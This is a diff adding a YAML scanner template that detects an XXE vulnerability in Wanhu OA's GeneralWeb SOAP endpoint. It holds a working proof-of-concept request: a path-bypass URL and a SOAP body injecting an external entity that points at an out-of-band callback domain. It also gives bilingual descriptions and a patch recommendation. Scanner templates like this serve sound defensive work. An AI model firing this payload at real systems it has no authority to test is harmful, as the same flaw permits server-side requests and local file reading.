@@ -1,0 +1,58 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-wanhu-generalweb-xxe
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /defaultroot/xfservices/././././GeneralWeb;1.js
+    Headers: "Content-Type: text/xml;charset=UTF-8\nSOAPAction: \"\""
+    PostData: "<soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\" xmlns:gen=\"http://com.whir.service/GeneralWeb\">\r\n   <soapenv:Header/>\r\n   <soapenv:Body>\r\n      <gen:OAManager>\r\n         <gen:input>&lt;?xml version=\"1.0\" encoding=\"UTF-8\"?&gt;\r\n&lt;!DOCTYPE root [\r\n&lt;!ENTITY x SYSTEM \"http://$oobDomain\"&gt;]&gt;\r\n&lt;root&gt;&amp;x;&lt;/root&gt;</gen:input>\r\n      </gen:OAManager>\r\n   </soapenv:Body>\r\n</soapenv:Envelope>"
+    AdditionalParams: ''
+    Remark: 'OAManager 入参为 XML 字符串，实体指向反连域名触发外连'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: ''
+    Logic: 'and'
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: 'CWE-611'
+CvssScore: '7.5'
+Fingerprint: '万户OA'
+Lang: [java]
+Tags: [xxe, oob]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 万户 OA GeneralWeb 服务 XXE（反连 OOB 判定）
+    Description: |
+      万户 OA /defaultroot/xfservices/././././GeneralWeb;1.js 的 OAManager 方法把入参当 XML 解析且未禁用外部实体，攻击者可注入 DOCTYPE 实体使服务端发起外连或读取本地文件。
+      判定依据（反连 OOB）：实体指向 $oobDomain，服务端解析即触发 DNS 回连；未配置反连平台时本模板判否（属漏报）。
+      已知边界：仅覆盖 /defaultroot/ 部署；有出网管控的目标可能无法回连，需要结合带内文件读取进一步确认。
+    Solution: |
+      升级万户 OA 补丁；解析入参 XML 时禁用 DTD 与外部实体（setFeature disallow-doctype-decl）。
+    AffectedProducts: 万户 OA（ezoffice）
+  en:
+    Name: Wanhu OA GeneralWeb Service XXE (OOB detection)
+    Description: |
+      The OAManager method behind /defaultroot/xfservices/././././GeneralWeb;1.js parses its input as XML with external entities enabled; an attacker can inject a DOCTYPE entity to force outbound connections or read local files.
+      Detection (OOB): the entity points at $oobDomain; any DNS callback proves parsing. Without the reverse platform the template judges negative (false negative).
+      Limits: /defaultroot/ deployments only; egress-controlled targets may not call back.
+    Solution: |
+      Apply Wanhu patch; disable DTD/external entities when parsing input XML.
+    AffectedProducts: Wanhu OA
